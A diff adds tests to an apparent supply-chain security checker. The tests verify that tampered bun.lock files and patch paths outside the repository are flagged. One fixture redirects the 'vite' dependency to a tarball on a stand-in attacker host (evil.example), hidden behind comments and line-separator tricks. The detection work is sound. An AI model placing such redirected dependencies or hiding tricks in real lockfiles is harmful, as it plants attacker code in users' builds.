@@ -109,6 +109,42 @@ describe("supplyChainFindings", () => {
       ).toEqual(["install-script bun.lock", "install-script package.json"]);
     });
 
+    it("holds a comment or single quote, which bun never writes and reads its own way", () => {
+      const vite = '"vite": ["vite@8.3.8", "", {}, "sha512-v"]';
+      const evil =
+        '"packages": { "vite": ["vite@https://evil.example/x.tgz", {}] },';
+      for (const hidden of [
+        `// note\r${evil}\r`,
+        `// note\u2028${evil}\u2028`,
+        `/* note */`,
+        `'x': 1,`,
+      ]) {
+        expect(
+          flagged([
+            {
+              after: `{ ${WORKSPACES}, ${hidden} "packages": { ${vite} } }`,
+              before: lock([vite]),
+              path: "bun.lock",
+            },
+          ]),
+        ).toContain("install-script bun.lock");
+      }
+    });
+
+    it("holds a patch named outside the repository on every change", () => {
+      const named = patchFilesOf(
+        `{ "patchedDependencies": { "a@1.0.0": "../domicile/patches/a.patch", "b@1.0.0": "/tmp/b.patch", "c@1.0.0": "patches/c.patch" } }`,
+      );
+      expect(
+        patchFileFindings(["src/a.ts"], named).map(
+          ({ path, subject }) => `${path} ${subject}`,
+        ),
+      ).toEqual([
+        "bun.lock ../domicile/patches/a.patch",
+        "bun.lock /tmp/b.patch",
+      ]);
+    });
+
     it("reads a workspace package only by a workspace the lockfile has", () => {
       for (const spec of [
         "is-number@https://registry.npmjs.org/is-number/-/is-number-6.0.0.tgz?x@workspace:y",
